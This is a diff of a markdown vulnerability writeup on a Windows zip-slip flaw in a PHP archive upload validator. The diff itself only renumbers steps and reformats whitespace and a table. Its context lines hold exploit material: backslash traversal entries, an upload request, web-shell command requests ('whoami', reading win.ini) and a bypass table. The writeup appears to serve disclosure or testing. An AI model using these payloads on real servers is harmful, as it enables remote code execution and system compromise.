@@ -34,7 +34,7 @@ For H5P or other format-specific containers, rename `.zip` to expected extension
 
 1. Upload crafted archive via normal file upload interface.
 
-5. Observe extraction behavior. Validator checks:
+2. Observe extraction behavior. Validator checks:
 
 ```php
 // Known-bad: only checks Unix separator /
@@ -44,7 +44,7 @@ if (preg_match('/(^[\._]|\/[\._])/', $fileName) !== 0) {
 }
 ```
 
-6. PHP extracts entry. On Windows, `ZipArchive::extractTo()` resolves `\` as path separator:
+1. PHP extracts entry. On Windows, `ZipArchive::extractTo()` resolves `\` as path separator:
 
 ```php
 // ..\..\webroot\shell.php resolves relative to extraction root,
@@ -57,6 +57,7 @@ $zip->extractTo($extractionDir, $fileName);
 ## Example Requests and Responses
 
 **Upload request:**
+
 ```http
 POST /api/v1/content/upload HTTP/1.1
 Host: target.example.com
@@ -72,12 +73,14 @@ Content-Type: application/zip
 ```
 
 **Server response:**
+
 ```http
 HTTP/1.1 200 OK
 {"status":"ok","message":"Package uploaded successfully"}
 ```
 
 **Confirmation:**
+
 ```http
 GET /shell.php?cmd=whoami HTTP/1.1
 
@@ -125,7 +128,7 @@ GET /shell.php?cmd=type+C%3A%5CWindows%5Cwin.ini HTTP/1.1
 **Windows-specific bypass table:**
 
 | Bypass | Description |
-| --------|-------------|
+| -------- | ------------- |
 | `..\..\file` | Backslash traversal (Windows path separator) |
 | `\\.\\path` | Double-backslash UNC-style prefix |
 | `C:\absolute\path` | Absolute Windows path (PHP version dependent) |
